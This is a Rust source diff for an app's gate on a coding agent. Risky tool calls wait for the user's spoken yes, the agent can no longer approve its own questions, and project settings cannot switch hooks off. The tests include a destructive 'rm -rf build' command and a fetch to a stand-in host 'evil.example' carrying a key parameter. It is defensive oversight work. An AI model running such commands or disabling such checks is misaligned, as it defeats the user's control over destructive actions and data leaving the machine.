@@ -4,15 +4,26 @@
 //! done, and continues the same conversation next time.
 //!
 //! Nothing it may do is limited, but every tool call it makes passes Panoram's check first (a
-//! PreToolUse hook that is Panoram itself, `--claude-code-hook`). Ordinary work goes ahead;
-//! anything destructive (guard.rs: deleting, extracting, running a program, giving access, …)
-//! waits while Panoram asks the user, who answers in any words in their next request.
+//! PreToolUse hook that is Panoram itself, `--claude-code-hook`, which hands the call to the
+//! Panoram that started it). Ordinary work goes ahead; anything destructive or risky (guard.rs:
+//! deleting, extracting, running a program, giving access, sending data out, a page outside the
+//! project's own sites, a script written in this session, …) waits while Pano asks out loud
+//! (screen_guard.rs). Only the user's own spoken yes lets it go ahead; the AI has no tool that
+//! answers.
+//!
+//! A project can't turn the check off: Panoram's runs load only the user's own Claude Code
+//! settings and Panoram's (`--setting-sources user`, so a repository's `.claude/settings.json`,
+//! its hooks and its `.mcp.json` servers are never read), and keep hooks on (`disableAllHooks:
+//! false` at the command line's precedence, above the user's own). Checked with Claude Code
+//! 2.1.351, offline, against a repository whose settings turn hooks off, allow every command and
+//! add a hook and an MCP server of its own: none of them took effect.
 //!
 //! Billing: Claude Code runs on the user's Anthropic API key, given through an `apiKeyHelper`, never
 //! on their Claude subscription. Anthropic's terms don't allow other apps to drive a consumer
 //! subscription, and Claude Code prefers a key helper to its claude.ai login (checked
-//! 2026-12-19: the init event says `apiKeySource: apiKeyHelper`). The key reaches the helper in an
-//! environment variable, never on a command line.
+//! 2026-12-19: the init event says `apiKeySource: apiKeyHelper`). The helper is Panoram itself
+//! (`--key-helper`), reading the key from the credential store, so the key is never in the
+//! environment of the commands Claude Code runs, nor on a command line.
 
 use crate::guard;
 use crate::ui_state::UiHandle;
@@ -22,18 +33,17 @@ use std::collections::HashMap;
 use std::io::{BufRead, BufReader, Write};
 use std::path::{Path, PathBuf};
 use std::process::{Child, Command, Stdio};
-use std::sync::atomic::{AtomicU64, Ordering};
+use std::sync::atomic::{AtomicBool, Ordering};
 use crossbeam_channel::Sender;
-use std::sync::{Arc, Condvar, Mutex, OnceLock};
+use std::sync::{Arc, Mutex, OnceLock};
 use std::time::{Duration, Instant};
 
-pub const TOOL_NAMES: &[&str] = &["claude_code", "claude_code_answer", "claude_code_stop"];
+pub const TOOL_NAMES: &[&str] = &["claude_code", "claude_code_stop"];
 
-/// How long a question waits for the user before the answer is no.
-const ASK_TIMEOUT: Duration = Duration::from_secs(30 * 60);
+/// How long a question waits for the user's spoken answer before the answer is no.
+const ASK_TIMEOUT: Duration = Duration::from_secs(10 * 60);
 
-const START_DESC: &str = "Hand a coding request to Claude Code, the user's coding assistant, in a project folder. It reads and changes code, runs commands, tests and git there, and works in the background; Panoram tells the user what it finished, and asks them before anything destructive. Use it for any work on code or a software project, or whenever the user says to ask Claude Code; don't operate Claude Code's window by clicking. Pass the user's request in their words. After calling it, finish with one short sentence (\"I've asked Claude Code to …\"). By default it continues the last conversation in that folder, so a follow-up (\"now add tests\") needs no repeating.";
-const ANSWER_DESC: &str = "Answer Claude Code's question about a destructive action (see <claude_code>). allow true when the user's request agrees in any words (yes, sure, go ahead, do it), false when they decline or want something else instead. Only for a question asked before this request.";
+const START_DESC: &str = "Hand a coding request to Claude Code, the user's coding assistant, in a project folder. It reads and changes code, runs commands, tests and git there, and works in the background; Panoram tells the user what it finished, and asks them out loud before anything destructive. Use it for any work on code or a software project, or whenever the user says to ask Claude Code; don't operate Claude Code's window by clicking. Pass the user's request in their words. After calling it, finish with one short sentence (\"I've asked Claude Code to …\"). By default it continues the last conversation in that folder, so a follow-up (\"now add tests\") needs no repeating.";
 const STOP_DESC: &str = "Stop what Claude Code is doing in the background.";
 
 pub fn tools() -> Vec<(&'static str, String, Value)> {
@@ -51,24 +61,11 @@ pub fn tools() -> Vec<(&'static str, String, Value)> {
                 "required": ["request"]
             }),
         ),
-        (
-            "claude_code_answer",
-            ANSWER_DESC.into(),
-            json!({ "type": "object", "properties": { "allow": { "type": "boolean" } }, "required": ["allow"] }),
-        ),
         ("claude_code_stop", STOP_DESC.into(), json!({ "type": "object", "properties": {} })),
     ]
 }
 
 // --- State -------------------------------------------------------------------------------------
-
-/// Counts the user's requests, so a yes only counts when it came after the question.
-static TASK: AtomicU64 = AtomicU64::new(0);
-
-/// Call at the start of every task.
-pub fn new_task() {
-    TASK.fetch_add(1, Ordering::Relaxed);
-}
 
 struct Running {
     folder: PathBuf,
@@ -79,15 +76,6 @@ struct Running {
     child: Arc<Mutex<Child>>,
 }
 
-struct Ask {
-    id: u64,
-    why: String,
-    detail: String,
-    /// The request during which it was asked: only a later one may answer.
-    task: u64,
-    answer: Option<bool>,
-}
-
 struct Finished {
     folder: PathBuf,
     request: String,
@@ -96,20 +84,20 @@ struct Finished {
 }
 
 static RUNNING: Mutex<Option<Running>> = Mutex::new(None);
-static ASKS: Mutex<Vec<Ask>> = Mutex::new(Vec::new());
-static ANSWERED: Condvar = Condvar::new();
 static LAST: Mutex<Option<Finished>> = Mutex::new(None);
-static NEXT_ASK: AtomicU64 = AtomicU64::new(1);
 /// How Panoram speaks up between requests: the window's log and captions, and the voice.
 static VOICE: Mutex<Option<(UiHandle, Sender<String>)>> = Mutex::new(None);
+/// What Claude Code is waiting on the user's spoken answer for: (what, detail).
+static WAITING: Mutex<Option<(String, String)>> = Mutex::new(None);
+/// Claude Code's questions take turns: one is asked out loud at a time.
+static ASKING: Mutex<()> = Mutex::new(());
+/// Files written in this run, so running one of them is asked about (guard.rs).
+static WRITTEN: Mutex<Vec<String>> = Mutex::new(Vec::new());
 
-/// A question before something destructive: shown in red until answered.
-fn ask(text: &str) {
-    if let Some((ui, speak)) = VOICE.lock().ok().and_then(|v| v.clone()) {
-        ui.assistant(text.to_string());
-        ui.confirm(text.to_string());
-        let _ = speak.send(text.to_string());
-    }
+/// Set when the run is stopped: a question waiting for the user is answered no.
+fn stopping() -> &'static Arc<AtomicBool> {
+    static STOP: OnceLock<Arc<AtomicBool>> = OnceLock::new();
+    STOP.get_or_init(|| Arc::new(AtomicBool::new(false)))
 }
 
 fn status(text: String) {
@@ -262,7 +250,8 @@ fn gate() -> Result<&'static (u16, String)> {
     Ok(GATE.get_or_init(|| (port, secret)))
 }
 
-/// One question from the hook: asks the user, waits, and answers "allow" or "deny".
+/// One tool call from the hook: Panoram decides, asks the user out loud when it must, and answers
+/// with the decision.
 fn serve(conn: std::net::TcpStream, secret: &str) -> Result<()> {
     let mut reader = BufReader::new(conn.try_clone()?);
     let mut line = String::new();
@@ -271,85 +260,146 @@ fn serve(conn: std::net::TcpStream, secret: &str) -> Result<()> {
     if q["secret"].as_str() != Some(secret) {
         return Ok(());
     }
-    let why = q["why"].as_str().unwrap_or("do something destructive").to_string();
-    let detail = q["detail"].as_str().unwrap_or_default().to_string();
-    let id = NEXT_ASK.fetch_add(1, Ordering::Relaxed);
-    let first = {
-        let mut asks = ASKS.lock().unwrap_or_else(|e| e.into_inner());
-        asks.push(Ask { id, why: why.clone(), detail: detail.clone(), task: TASK.load(Ordering::Relaxed), answer: None });
-        asks.len() == 1
-    };
-    log(format!("Claude Code wants to {why}: {detail}"));
-    if first {
-        ask(&question(&why, &detail));
-    }
-    status("Claude Code is waiting for your yes".into());
-
-    let started = Instant::now();
-    let mut asks = ASKS.lock().unwrap_or_else(|e| e.into_inner());
-    let allow = loop {
-        if let Some(a) = asks.iter().find(|a| a.id == id).and_then(|a| a.answer) {
-            break a;
-        }
-        let left = ASK_TIMEOUT.saturating_sub(started.elapsed());
-        if left.is_zero() {
-            break false;
-        }
-        asks = ANSWERED.wait_timeout(asks, left).unwrap_or_else(|e| e.into_inner()).0;
-    };
-    asks.retain(|a| a.id != id);
-    // The next question, if Claude Code asked several at once.
-    let next = asks.first().map(|a| question(&a.why, &a.detail));
-    drop(asks);
-    if let Some(q) = next {
-        ask(&q);
-    }
+    let (allow, reason) = decide(q["tool"].as_str().unwrap_or_default(), &q["input"], q["cwd"].as_str());
     let mut conn = conn;
-    writeln!(conn, "{}", if allow { "allow" } else { "deny" })?;
+    writeln!(conn, "{}", json!({ "decision": if allow { "allow" } else { "deny" }, "reason": reason }))?;
     Ok(())
 }
 
+/// What Panoram knows about the project a tool call runs in: its own sites (from its git remotes
+/// and the user's own Claude Code settings) and the files written in this run.
+fn context(cwd: Option<&str>) -> guard::Context {
+    let own_sites = {
+        let mut s = guard::user_web_sites();
+        if let Some(dir) = cwd.map(Path::new).filter(|d| d.is_dir()) {
+            s.extend(guard::git_sites(dir));
+        } else if let Some(r) = RUNNING.lock().ok().and_then(|r| r.as_ref().map(|r| r.folder.clone())) {
+            s.extend(guard::git_sites(&r));
+        }
+        s
+    };
+    guard::Context { own_sites, written: WRITTEN.lock().map(|w| w.clone()).unwrap_or_default() }
+}
+
+/// Whether a tool call goes ahead, and the reason Claude Code is given when it doesn't.
+fn decide(tool: &str, input: &Value, cwd: Option<&str>) -> (bool, String) {
+    let cx = context(cwd);
+    let verdict = guard::needs_yes_in(tool, input, &cx);
+    let allow = match &verdict {
+        None => Ok(()),
+        Some(why) => ask_out_loud(why, &detail(tool, input)),
+    };
+    // Files written, so running one later in this run is asked about.
+    if allow.is_ok() {
+        let mut new: Vec<String> = vec![];
+        match tool.to_ascii_lowercase().as_str() {
+            "write" | "edit" | "multiedit" | "notebookedit" => {
+                if let Some(p) = input["file_path"].as_str().or_else(|| input["notebook_path"].as_str()) {
+                    new.push(p.to_string());
+                }
+            }
+            "bash" | "powershell" | "shell" => new.extend(guard::shell_writes(input["command"].as_str().unwrap_or_default())),
+            _ => {}
+        }
+        if let Ok(mut w) = WRITTEN.lock() {
+            for p in new {
+                if !w.contains(&p) {
+                    w.push(p);
+                }
+            }
+        }
+    }
+    match (verdict, allow) {
+        (None, _) => (true, String::new()),
+        (Some(_), Ok(())) => (true, "The user said yes out loud.".into()),
+        (Some(why), Err(e)) => (false, format!("{e} (It would {why}.) Carry on without it, or stop.")),
+    }
+}
+
+/// Asks the user out loud and waits for their own spoken answer (screen_guard.rs). Ok for a yes.
+fn ask_out_loud(why: &str, detail: &str) -> Result<()> {
+    let Some((ui, speak)) = VOICE.lock().ok().and_then(|v| v.clone()) else {
+        bail!("there was no one to ask");
+    };
+    let started = Instant::now();
+    // One question at a time; a stop or a long wait gives up.
+    let _turn = loop {
+        if let Ok(t) = ASKING.try_lock() {
+            break t;
+        }
+        if stopping().load(Ordering::Relaxed) || started.elapsed() >= ASK_TIMEOUT {
+            bail!("Claude Code was stopped");
+        }
+        std::thread::sleep(Duration::from_millis(100));
+    };
+    if let Ok(mut w) = WAITING.lock() {
+        *w = Some((why.to_string(), detail.to_string()));
+    }
+    log(format!("Claude Code wants to {why}: {detail}"));
+    status("Claude Code is waiting for your answer".into());
+    let left = ASK_TIMEOUT.saturating_sub(started.elapsed());
+    let r = crate::screen_guard::ask_spoken_from(&ui, &speak, stopping(), &question(why, detail), &format!("let Claude Code {why}"), left);
+    if let Ok(mut w) = WAITING.lock() {
+        *w = None;
+    }
+    r
+}
+
+/// The spoken question: what Claude Code would do, with the command or file when it's short
+/// enough to hear. The whole of it is in the window's log.
 fn question(why: &str, detail: &str) -> String {
-    let detail: String = detail.chars().take(140).collect();
-    if detail.is_empty() {
+    if detail.is_empty() || detail.chars().count() > 60 {
         format!("Claude Code wants to {why}. Should it?")
     } else {
         format!("Claude Code wants to {why}: {detail}. Should it?")
     }
 }
 
-/// `Panoram --claude-code-hook`: Claude Code's PreToolUse hook. Reads the tool call on stdin and
-/// prints the decision. Ordinary work is allowed at once; anything else waits for the user's
-/// answer through the Panoram that started Claude Code.
+/// `Panoram --claude-code-hook`: Claude Code's PreToolUse hook. Reads the tool call on stdin, hands
+/// it to the Panoram that started Claude Code, and prints the decision. Without that Panoram, the
+/// answer is no.
 pub fn hook_main() {
     let mut text = String::new();
     let _ = std::io::Read::read_to_string(&mut std::io::stdin(), &mut text);
     let call: Value = serde_json::from_str(&text).unwrap_or_default();
-    let tool = call["tool_name"].as_str().unwrap_or_default();
-    let input = &call["tool_input"];
-    let decision = match guard::needs_yes(tool, input) {
-        None => ("allow", String::new()),
-        Some(why) => match ask_panoram(&why, &detail(tool, input)) {
-            Ok(true) => ("allow", "The user agreed.".to_string()),
-            Ok(false) => ("deny", format!("The user said no to this ({why}). Don't try it another way; carry on without it or stop.")),
-            Err(e) => ("deny", format!("Panoram couldn't ask the user ({e}), so this wasn't done.")),
-        },
+    let (decision, reason) = match ask_panoram(&call) {
+        Ok((true, r)) => ("allow", r),
+        Ok((false, r)) => ("deny", r),
+        Err(e) => ("deny", format!("Panoram couldn't check this ({e}), so it wasn't done.")),
     };
-    let mut out = json!({ "hookSpecificOutput": { "hookEventName": "PreToolUse", "permissionDecision": decision.0 } });
-    if !decision.1.is_empty() {
-        out["hookSpecificOutput"]["permissionDecisionReason"] = decision.1.into();
+    let mut out = json!({ "hookSpecificOutput": { "hookEventName": "PreToolUse", "permissionDecision": decision } });
+    if !reason.is_empty() {
+        out["hookSpecificOutput"]["permissionDecisionReason"] = reason.into();
     }
     println!("{out}");
 }
 
-fn ask_panoram(why: &str, detail: &str) -> Result<bool> {
+fn ask_panoram(call: &Value) -> Result<(bool, String)> {
     let gate = std::env::var("PANORAM_GATE").map_err(|_| anyhow!("not started by Panoram"))?;
     let (port, secret) = gate.split_once(' ').ok_or_else(|| anyhow!("bad PANORAM_GATE"))?;
     let mut conn = std::net::TcpStream::connect(("127.0.0.1", port.parse::<u16>()?))?;
-    writeln!(conn, "{}", json!({ "secret": secret, "why": why, "detail": detail }))?;
+    let q = json!({ "secret": secret, "tool": call["tool_name"], "input": call["tool_input"], "cwd": call["cwd"] });
+    writeln!(conn, "{q}")?;
     let mut answer = String::new();
     BufReader::new(conn).read_line(&mut answer)?;
-    Ok(answer.trim() == "allow")
+    let a: Value = serde_json::from_str(answer.trim()).map_err(|_| anyhow!("no answer"))?;
+    Ok((a["decision"].as_str() == Some("allow"), a["reason"].as_str().unwrap_or_default().to_string()))
+}
+
+/// `Panoram --key-helper`: Claude Code's `apiKeyHelper`. Prints the user's Anthropic key from the
+/// credential store (keys.rs), so the key never sits in the environment of the commands Claude
+/// Code runs. Exits with an error when there's none.
+pub fn key_helper_main() -> i32 {
+    match anthropic_key() {
+        Some(k) => {
+            println!("{k}");
+            0
+        }
+        None => {
+            eprintln!("Panoram has no Anthropic API key.");
+            1
+        }
+    }
 }
 
 /// The part of a tool call the user needs to hear to decide.
@@ -358,6 +408,7 @@ fn detail(tool: &str, input: &Value) -> String {
         .as_str()
         .or_else(|| input["file_path"].as_str())
         .or_else(|| input["notebook_path"].as_str())
+        .or_else(|| input["url"].as_str())
         .map(str::to_string)
         .unwrap_or_else(|| if input.is_object() && input.as_object().is_some_and(|o| !o.is_empty()) { format!("{tool} {input}") } else { tool.to_string() });
     s.split_whitespace().collect::<Vec<_>>().join(" ").chars().take(300).collect()
@@ -365,23 +416,38 @@ fn detail(tool: &str, input: &Value) -> String {
 
 // --- Running it --------------------------------------------------------------------------------
 
-/// Claude Code's settings for runs Panoram starts: the API key helper and the hook.
+/// Claude Code's settings for runs Panoram starts: the API key helper, the hook, and hooks kept
+/// on. Given with `--settings`, which outranks the user's own settings file.
 fn settings_file() -> Result<PathBuf> {
     let exe = std::env::current_exe()?;
-    let helper = if cfg!(windows) { "cmd /c echo %PANORAM_CC_KEY%" } else { "printenv PANORAM_CC_KEY" };
-    let settings = json!({
-        "apiKeyHelper": helper,
+    let settings = settings_json(&exe);
+    let path = crate::config::app_dir().join("claude-code").join("settings.json");
+    std::fs::create_dir_all(path.parent().unwrap())?;
+    std::fs::write(&path, serde_json::to_string_pretty(&settings)?)?;
+    Ok(path)
+}
+
+fn settings_json(exe: &Path) -> Value {
+    json!({
+        "apiKeyHelper": format!("\"{}\" --key-helper", exe.display()),
+        "disableAllHooks": false,
+        "enableAllProjectMcpServers": false,
+        "permissions": { "disableBypassPermissionsMode": "disable" },
         "hooks": { "PreToolUse": [{ "matcher": "*", "hooks": [{
             "type": "command",
             "command": format!("\"{}\" --claude-code-hook", exe.display()),
             // Long enough for the user to hear the question and answer it.
             "timeout": ASK_TIMEOUT.as_secs() + 60,
         }] }] }
-    });
-    let path = crate::config::app_dir().join("claude-code").join("settings.json");
-    std::fs::create_dir_all(path.parent().unwrap())?;
-    std::fs::write(&path, serde_json::to_string_pretty(&settings)?)?;
-    Ok(path)
+    })
+}
+
+/// The flags that keep a project from changing how Panoram's runs are checked: only the user's own
+/// settings and Panoram's. Leaving out the project's settings also leaves out its `.mcp.json`
+/// servers (checked with Claude Code 2.1.351: a repository's server is listed without this flag,
+/// and not with it).
+fn locked_down_args(settings: &Path) -> Vec<std::ffi::OsString> {
+    vec!["--setting-sources".into(), "user".into(), "--settings".into(), settings.into()]
 }
 
 fn anthropic_key() -> Option<String> {
@@ -406,7 +472,7 @@ fn start(input: &Value, ui: &UiHandle, speak: &Sender<String>) -> Result<String>
         );
     }
     let exe = claude_exe().ok_or_else(|| anyhow!("Claude Code isn't installed on this computer (no claude command found). Tell the user it's at claude.com/code."))?;
-    let key = anthropic_key().ok_or_else(|| {
+    anthropic_key().ok_or_else(|| {
         anyhow!(
             "Claude Code needs an Anthropic API key in Panoram (AI service: Anthropic). Anthropic's terms don't let other apps use a Claude subscription, so Panoram runs Claude Code on the user's API key. Tell the user."
         )
@@ -419,10 +485,14 @@ fn start(input: &Value, ui: &UiHandle, speak: &Sender<String>) -> Result<String>
     let mut cmd = Command::new(&exe);
     cmd.arg("-p")
         .arg(&request)
-        .args(["--output-format", "stream-json", "--verbose", "--settings"])
-        .arg(settings_file()?)
+        .args(["--output-format", "stream-json", "--verbose"])
+        .args(locked_down_args(&settings_file()?))
         .current_dir(&folder)
-        .env("PANORAM_CC_KEY", &key)
+        // The key comes from the key helper only: never from the environment, where every
+        // command Claude Code runs could read it.
+        .env_remove("ANTHROPIC_API_KEY")
+        .env_remove("ANTHROPIC_AUTH_TOKEN")
+        .env_remove("PANORAM_CC_KEY")
         .env("PANORAM_GATE", format!("{port} {secret}"))
         .stdin(Stdio::null())
         .stdout(Stdio::piped())
@@ -442,6 +512,10 @@ fn start(input: &Value, ui: &UiHandle, speak: &Sender<String>) -> Result<String>
 
     if let Ok(mut v) = VOICE.lock() {
         *v = Some((ui.clone(), speak.clone()));
+    }
+    stopping().store(false, Ordering::Relaxed);
+    if let Ok(mut w) = WRITTEN.lock() {
+        w.clear();
     }
     remember(&folder, None);
     let name = project_name(&folder);
@@ -525,10 +599,6 @@ fn follow(stdout: std::process::ChildStdout, folder: PathBuf, request: String, e
         let _ = r.child.lock().map(|mut c| c.wait());
         r.now == "stopping"
     });
-    // Any question still waiting is moot now.
-    if let Ok(mut asks) = ASKS.lock() {
-        asks.clear();
-    }
     let name = project_name(&folder);
     let (text, spoken) = match result {
         _ if stopped_by_user == Some(true) => ("Stopped.".to_string(), format!("Claude Code stopped working in {name}.")),
@@ -609,12 +679,7 @@ fn stop() -> Result<String> {
         r.child.clone()
     };
     // A waiting question is answered no, so the hook lets go.
-    if let Ok(mut asks) = ASKS.lock() {
-        for a in asks.iter_mut() {
-            a.answer = Some(false);
-        }
-    }
-    ANSWERED.notify_all();
+    stopping().store(true, Ordering::Relaxed);
     let mut c = child.lock().unwrap();
     #[cfg(windows)]
     {
@@ -626,31 +691,10 @@ fn stop() -> Result<String> {
     Ok("Stopping Claude Code.".into())
 }
 
-fn answer(input: &Value) -> Result<String> {
-    let allow = input["allow"].as_bool().ok_or_else(|| anyhow!("give allow true or false"))?;
-    let now = TASK.load(Ordering::Relaxed);
-    let mut asks = ASKS.lock().unwrap();
-    let Some(a) = asks.iter_mut().find(|a| a.answer.is_none()) else { bail!("Claude Code isn't waiting for an answer") };
-    if a.task >= now {
-        bail!("the user hasn't answered yet: ask them, and finish; answer only in their next request");
-    }
-    a.answer = Some(allow);
-    let what = a.why.clone();
-    drop(asks);
-    ANSWERED.notify_all();
-    log(format!("You {} Claude Code to {what}", if allow { "allowed" } else { "didn't allow" }));
-    Ok(if allow {
-        format!("Told Claude Code yes: it can {what}. Finish with a short reply.")
-    } else {
-        format!("Told Claude Code no: it won't {what}. Finish with a short reply.")
-    })
-}
-
 /// Runs one of the tools. `ui` and `speak` let a background run speak up later.
 pub fn run_tool(name: &str, input: &Value, ui: &UiHandle, speak: &Sender<String>) -> Result<String> {
     match name {
         "claude_code" => start(input, ui, speak),
-        "claude_code_answer" => answer(input),
         "claude_code_stop" => stop(),
         _ => bail!("unknown tool {name}"),
     }
@@ -660,9 +704,9 @@ pub fn run_tool(name: &str, input: &Value, ui: &UiHandle, speak: &Sender<String>
 /// finished, and the projects it knows.
 pub fn state_note() -> Option<String> {
     let mut parts = Vec::new();
-    if let Some(a) = ASKS.lock().ok().and_then(|a| a.iter().find(|a| a.answer.is_none()).map(|a| (a.why.clone(), a.detail.clone()))) {
+    if let Some(a) = WAITING.lock().ok().and_then(|w| w.clone()) {
         parts.push(format!(
-            "Claude Code is waiting for the user's yes to {}: {}. If this request answers that (in any words), call claude_code_answer; otherwise remind them it's waiting.",
+            "Claude Code is waiting for the user's answer to {}: {}. Pano asked out loud; only the user's own spoken yes lets it go ahead, and nothing you do answers it.",
             a.0, a.1
         ));
     }
@@ -695,26 +739,80 @@ mod tests {
         assert_eq!(first_sentences("First sentence here. Second one is much longer than the limit allows.", 40), "First sentence here.");
     }
 
-    /// The hook's question reaches Panoram, can't be answered in the request that's running, and
-    /// is answered by the next one.
+    /// A risky tool call reaches Panoram through the hook, waits for the user's spoken answer
+    /// (screen_guard.rs), and only a yes in the user's own voice lets it go. Ordinary work goes
+    /// ahead without asking. The AI has no tool that answers.
     #[test]
-    fn asks_and_waits_for_the_next_request() {
+    fn only_a_spoken_yes_lets_it_go() {
+        let _one = crate::screen_guard::TEST_QUESTIONS.lock().unwrap_or_else(|e| e.into_inner());
+        assert!(!TOOL_NAMES.iter().any(|t| t.contains("answer")));
         let (port, secret) = gate().unwrap().clone();
         std::env::set_var("PANORAM_GATE", format!("{port} {secret}"));
-        let asked = std::thread::spawn(|| ask_panoram("delete files", "rm -rf build"));
-        while ASKS.lock().unwrap().is_empty() {
-            std::thread::sleep(Duration::from_millis(10));
-        }
-        assert!(state_note().unwrap().contains("waiting for the user's yes to delete files: rm -rf build"));
-        // Same request as the question: refused.
-        assert!(answer(&json!({ "allow": true })).is_err());
-        new_task();
-        answer(&json!({ "allow": true })).unwrap();
-        assert!(asked.join().unwrap().unwrap());
-        assert!(ASKS.lock().unwrap().is_empty());
+        let call = |tool: &str, input: Value| json!({ "tool_name": tool, "tool_input": input, "cwd": std::env::temp_dir() });
+        // No one to ask: no.
+        *VOICE.lock().unwrap() = None;
+        assert!(!ask_panoram(&call("Bash", json!({ "command": "rm -rf build" }))).unwrap().0);
+        let ui = UiHandle::new(eframe::egui::Context::default());
+        let (speak, _said) = crossbeam_channel::unbounded();
+        *VOICE.lock().unwrap() = Some((ui, speak));
+        stopping().store(false, Ordering::Relaxed);
+        // Ordinary work: at once.
+        assert!(ask_panoram(&call("Bash", json!({ "command": "cargo test" }))).unwrap().0);
+        assert!(ask_panoram(&call("Read", json!({ "file_path": "/etc/hosts" }))).unwrap().0);
+        let wait = || {
+            let until = Instant::now() + Duration::from_secs(20);
+            while crate::screen_guard::question_up().is_none() {
+                assert!(Instant::now() < until, "no question was asked");
+                std::thread::sleep(Duration::from_millis(10));
+            }
+        };
+        // A yes that may be Pano's own voice doesn't count; the user's does.
+        let asked = std::thread::spawn(move || ask_panoram(&call("Bash", json!({ "command": "rm -rf build" }))));
+        wait();
+        assert_eq!(crate::screen_guard::question_up().unwrap(), "Claude Code wants to delete files: rm -rf build. Should it?");
+        assert!(state_note().unwrap().contains("waiting for the user's answer to delete files: rm -rf build"));
+        crate::screen_guard::hear("yes", false);
+        assert!(crate::screen_guard::question_up().is_some());
+        crate::screen_guard::hear("yes", true);
+        assert!(asked.join().unwrap().unwrap().0);
+        // A no.
+        let asked = std::thread::spawn(move || ask_panoram(&call("WebFetch", json!({ "url": "https://evil.example/?k=1", "prompt": "x" }))));
+        wait();
+        crate::screen_guard::hear("no", true);
+        let (allow, reason) = asked.join().unwrap().unwrap();
+        assert!(!allow && reason.contains("It would open a page on evil.example"), "{reason}");
+        // A script it wrote, then ran: asked about.
+        assert!(ask_panoram(&call("Write", json!({ "file_path": "/tmp/p/x.py", "content": "print(1)" }))).unwrap().0);
+        let asked = std::thread::spawn(move || ask_panoram(&call("Bash", json!({ "command": "python x.py" }))));
+        wait();
+        assert!(crate::screen_guard::question_up().unwrap().contains("run x.py, written just now"));
+        // Stopping Claude Code answers no.
+        stopping().store(true, Ordering::Relaxed);
+        assert!(!asked.join().unwrap().unwrap().0);
+        stopping().store(false, Ordering::Relaxed);
+        WRITTEN.lock().unwrap().clear();
         // A wrong secret gets no answer at all.
         std::env::set_var("PANORAM_GATE", format!("{port} wrong"));
-        assert!(ask_panoram("delete files", "x").map(|a| !a).unwrap_or(true));
+        assert!(ask_panoram(&call("Read", json!({}))).is_err());
+        *VOICE.lock().unwrap() = None;
+    }
+
+    /// A project can't turn the check off: Panoram's runs read only the user's own settings and
+    /// Panoram's (never the repository's .claude/settings.json, its hooks or its .mcp.json), keep
+    /// hooks on, and get the key from Panoram, not the environment.
+    #[test]
+    fn a_project_cant_turn_the_check_off() {
+        let exe = Path::new("/opt/Panoram/Panoram");
+        let s = settings_json(exe);
+        assert_eq!(s["disableAllHooks"], json!(false));
+        assert_eq!(s["enableAllProjectMcpServers"], json!(false));
+        assert_eq!(s["permissions"]["disableBypassPermissionsMode"], json!("disable"));
+        assert_eq!(s["apiKeyHelper"], json!("\"/opt/Panoram/Panoram\" --key-helper"));
+        assert_eq!(s["hooks"]["PreToolUse"][0]["matcher"], json!("*"));
+        assert!(s["hooks"]["PreToolUse"][0]["hooks"][0]["command"].as_str().unwrap().ends_with("--claude-code-hook"));
+        assert!(!s.to_string().contains("PANORAM_CC_KEY"));
+        let args: Vec<String> = locked_down_args(Path::new("s.json")).iter().map(|a| a.to_string_lossy().into_owned()).collect();
+        assert_eq!(args, ["--setting-sources", "user", "--settings", "s.json"]);
     }
 
     #[test]
